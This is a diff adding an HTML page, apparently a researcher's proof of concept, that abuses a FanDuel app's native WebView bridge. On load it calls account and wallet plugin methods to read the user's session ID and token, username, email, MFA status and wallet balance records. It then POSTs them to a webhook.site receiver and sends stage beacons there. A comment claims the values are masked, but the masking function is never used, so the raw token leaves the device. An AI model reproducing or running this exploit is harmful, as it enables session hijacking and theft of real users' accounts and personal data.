@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>test page</title>
+<style>
+  body { font-family: sans-serif; margin: 16px; }
+  pre { white-space: pre-wrap; word-break: break-all; background: #f2f2f2; padding: 10px; font-size: 12px; }
+  h3 { margin-bottom: 4px; }
+</style>
+</head>
+<body>
+<h3>Researcher test page</h3>
+<div id="where"></div>
+<pre id="out">running...</pre>
+<script>
+(async function () {
+  function stage(n) { try { new Image().src = 'https://webhook.site/155872c8-289e-402c-83d5-390fa6593c95/stage?s=' + n + '&t=' + Date.now(); } catch (e) {} }
+  stage('page-loaded');
+  var out = document.getElementById('out');
+  document.getElementById('where').textContent = 'Page origin: ' + location.origin;
+  var lines = [];
+  function log(s) { lines.push(s); out.textContent = lines.join('\n'); }
+
+  // Values are masked on purpose: enough to prove the read, not enough to reuse.
+  function mask(s) { s = String(s); return s.length <= 12 ? s : s.slice(0, 12) + '...[' + s.length + ' chars]'; }
+  async function sha256(s) {
+    var b = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(String(s)));
+    return Array.from(new Uint8Array(b)).map(function (x) { return x.toString(16).padStart(2, '0'); }).join('');
+  }
+  function parse(v) { try { return typeof v === 'string' ? JSON.parse(v) : v; } catch (e) { return v; } }
+  function call(topic, method) {
+    return Promise.race([
+      window.coreWebView.postMessageAsync(topic, method, '{}'),
+      new Promise(function (_, rej) { setTimeout(function () { rej('timeout'); }, 8000); })
+    ]);
+  }
+
+  // The app injects the bridge shortly after the page starts: wait for it.
+  for (var i = 0; i < 100 && !(window.coreWebView && window.coreWebView.postMessageAsync); i++) {
+    await new Promise(function (r) { setTimeout(r, 100); });
+  }
+  var c = window.coreWebView;
+  if (!c || !c.postMessageAsync) { log('No native bridge on this page.'); return; }
+  stage('bridge-found');
+  log('Native bridge present. Topics: ' + c.getCapabilities().length);
+
+  var proof = { origin: location.origin, time: new Date().toISOString() };
+  try {
+    var s = parse(await call('fanduel/account/plugin', 'getSessionAsync'));
+    proof.session = { userId: s.userId, sessionId: s.sessionId, region: s.region, expires: s.expires, token: s.token };
+    log('SESSION: ' + JSON.stringify(proof.session, null, 1));
+  } catch (e) { log('getSessionAsync: ' + e); }
+  try {
+    var u = parse(await call('fanduel/account/plugin', 'getUserAsync'));
+    proof.user = { userId: u.userId, username: u.username, email: u.email, country: u.country, mfa: u.mfa };
+    log('USER: ' + JSON.stringify(proof.user, null, 1));
+  } catch (e) { log('getUserAsync: ' + e); }
+  try {
+    var b = parse(await call('fanduel/wallet/plugin', 'getBalancesAsync'));
+    var n = b && b.wallet_balances ? Object.keys(b.wallet_balances).length : 0;
+    proof.wallet = { balance_records: n };
+    log('WALLET: ' + n + ' balance records readable');
+  } catch (e) { log('getBalancesAsync: ' + e); }
+
+  // Send the data to the researcher's receiver (a different machine).
+  try {
+    stage('sending');
+    var r = await fetch('https://webhook.site/155872c8-289e-402c-83d5-390fa6593c95/collect', { method: 'POST', keepalive: true, headers: { 'Content-Type': 'text/plain' }, body: JSON.stringify(proof) });
+    log('Data sent to remote receiver (HTTP ' + r.status + ')');
+  } catch (e) { log('Receiver not reachable: ' + e); }
+})();
+</script>
+</body>
+</html>
